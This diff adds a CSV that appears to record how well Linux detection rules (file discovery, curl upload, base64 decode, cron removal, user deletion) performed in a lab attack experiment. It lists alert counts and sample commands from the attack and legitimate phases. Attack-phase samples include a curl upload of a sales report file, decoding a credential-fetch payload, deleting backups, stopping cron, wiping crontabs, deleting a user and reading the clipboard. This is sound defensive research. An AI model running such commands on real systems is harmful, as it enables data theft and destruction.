@@ -1,0 +1,19 @@
+regla,nivel,avisos_durante_ataque,casos_distintos_durante_ataque,avisos_en_preparacion,avisos_legitimo_72h,ejemplo_comando_durante_ataque,ejemplo_comando_legitimo
+File and Directory Discovery - Linux,informational,572,55,2064,17,find /var/lib/landscape/landscape-sysinfo.cache -newermt now-1 minutes,find /var/crash/. ! -name . -prune -type d -regextype posix-extended -regex .*/[0-9]{12}$ ( -mtime +7 ) -exec rm -Rf -- {} ;
+Local System Accounts Discovery Attempt - Linux,low,405,55,1361,0,id -u,
+System Information Discovery,informational,547,53,2101,30,uname -o,uname -o
+File Deletion,informational,24,12,296,36,rm -rf /home/angel/lab-legit/copias_seguridad,rm -f /tmp/tmp.CwkO1vwrDd /tmp/tmp.tj5NsL45sL /tmp/tmp.rySxoRbZZX
+Curl Usage on Linux,low,595,10,3,931,curl --silent --show-error --max-time 10 --request POST --header Content-Type: text/csv --data-binary @/home/angel/lab-attack/ATA009/informe_ventas_2026-Q3.csv --output /dev/null --write-out HTTP=%{ht,curl -s --max-time 5 http://192.168.65.1:5000/api/machines?q=
+Suspicious Curl File Upload - Linux,medium,20,7,0,21,curl --silent --show-error --max-time 10 --request POST --header Content-Type: text/csv --data-binary @/home/angel/lab-attack/ATA009/informe_ventas_2026-Q3.csv --output /dev/null --write-out HTTP=%{ht,"curl -sS -A TFG-Legit/1.0 (Linux; x86_64; sesion-web) -b /home/angel/.cache/tfg-web/cookies.txt -H Accept: text/plain;q=0.9,*/*;q=0.8 -X POST --data consulta_buzon_d1_r1 -o /home/angel/.cache/tfg-web/"
+DD File Overwrite,low,17,6,1,0,dd if=/dev/zero of=/home/angel/lab-legit/ATA002_scratch_dd.txt bs=1M count=1,
+Decode Base64 Encoded Text,low,8,2,0,0,base64 -d /home/angel/lab-attack/ATA035/ATA035_credfetch.b64,
+Execution Of Script Located In Potentially Suspicious Directory,medium,4,2,6,1,"sh -c ""/usr/bin/xkbcomp"" -w 1 ""-R/usr/share/X11/xkb"" -xkm ""-"" -em1 ""The XKEYBOARD keymap compiler (xkbcomp) reports:"" -emp ""> "" -eml ""Errors from xkbcomp are not fatal to the X server"" ""/tmp/server-99",bash -c cd /home/angel/Documentos/campana_fp/C-06 && mkdir -p /home/angel/Documentos/campana_fp/C-06/tmp && echo 'temporal del dia' > /home/angel/Documentos/campana_fp/C-06/tmp/borrador_tmp.txt && ech
+System Network Discovery - Linux,informational,60,2,0,5,ip link add vrefa0 type veth peer name vrefb0,ip -brief addr
+Disable Or Stop Services,medium,2,1,0,0,systemctl stop cron,
+Crontab Enumeration,low,6,1,0,1,crontab -l,crontab -l
+Remove Scheduled Cron Task/Job,medium,2,1,0,0,crontab -r,
+User Has Been Deleted Via Userdel,medium,2,1,0,0,userdel -r tfg-victim01,
+Clipboard Collection with Xclip Tool,low,2,1,0,0,xclip -selection clipboard -o,
+Nohup Execution,medium,0,0,4,2,,nohup /home/angel/ghosts-client/ghosts.client.linux
+Suspicious Curl Change User Agents - Linux,medium,0,0,0,67,,"curl -sS -A TFG-Legit/1.0 (Linux; x86_64; sesion-web) -c /home/angel/.cache/tfg-web/cookies.txt -H Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8 -H Accept-Language: es-ES,es;"
+Bash Interactive Shell,low,0,0,0,4,,"bash -c cd /home/angel/Documentos/informes && sed -i 's/;/,/g' /home/angel/Documentos/informes/export.csv"
